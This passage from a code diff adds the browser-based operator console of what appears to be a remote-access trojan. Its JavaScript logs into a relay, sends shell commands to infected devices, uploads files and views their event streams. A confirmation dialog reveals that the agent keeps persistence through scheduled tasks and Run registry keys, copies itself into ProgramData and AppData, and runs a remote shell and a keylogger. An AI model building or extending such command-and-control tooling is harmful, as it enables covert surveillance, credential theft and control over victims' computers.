+    btn.disabled = true;
+    try {
+      await start(key);
+    } catch (ex) {
+      err.textContent = ex.status === 401 ? 'wrong access key' : ('cannot reach relay: ' + ex.message);
+    } finally {
+      btn.disabled = false;
+    }
+  });
+
+  $('#btn-lock').addEventListener('click', () => showLogin(''));
+  $('#btn-clear').addEventListener('click', () => {
+    if (!selected) return;
+    eventsByDev.delete(selected);
+    renderedDev = null;
+    eventsRev++;
+    renderTerminal();
+  });
+
+  $('#cmd-form').addEventListener('submit', (e) => {
+    e.preventDefault();
+    const input = $('#cmd-input');
+    const v = input.value;
+    if (!v.trim()) return;
+    if (hist[hist.length - 1] !== v) hist.push(v);
+    histIdx = hist.length;
+    input.value = '';
+    sendCommand(v);
+  });
+
+  $('#cmd-input').addEventListener('keydown', (e) => {
+    if (e.key === 'ArrowUp') {
+      if (!hist.length) return;
+      e.preventDefault();
+      histIdx = Math.max(0, histIdx - 1);
+      $('#cmd-input').value = hist[histIdx] || '';
+    } else if (e.key === 'ArrowDown') {
+      if (!hist.length) return;
+      e.preventDefault();
+      histIdx = Math.min(hist.length, histIdx + 1);
+      $('#cmd-input').value = hist[histIdx] || '';
+    }
+  });
+
+  document.querySelectorAll('[data-cmd]').forEach((btn) => {
+    btn.addEventListener('click', () => {
+      if (!selected) return;
+      const cmd = btn.dataset.cmd;
+      if (btn.dataset.confirm) {
+        const d = selectedDev();
+        const ok = confirm(btn.dataset.confirm + ' on device #' + selected + (d ? ' (' + d.name + ')' : '') + '?\n\n' +
+          'The agent disarms persistence, deletes both scheduled tasks and HKCU/HKLM Run entries, removes the ' +
+          'ProgramData + AppData copies, stops its shell + keylogger, deletes its own exe and exits. ' +
+          'It will not reconnect.');
+        if (!ok) return;
+      }
+      sendCommand(cmd);
+    });
+  });
+
+  $('#btn-upload').addEventListener('click', doUpload);
+
+  // ------------------------------------------------------------- boot ---
+  (async function boot() {
+    let saved = '';
+    try { saved = localStorage.getItem('ds_key') || ''; } catch (_) {}
+    if (!saved) { showLogin(''); return; }
+    $('#login').hidden = true;
+    $('#app').hidden = false;
+    try {
+      await start(saved);
+    } catch (e) {
+      showLogin(e.status === 401 ? 'saved key rejected — enter it again' : 'relay unreachable — ' + e.message);
+    }
+  })();
+})();
+</script>
+</body>
+</html>
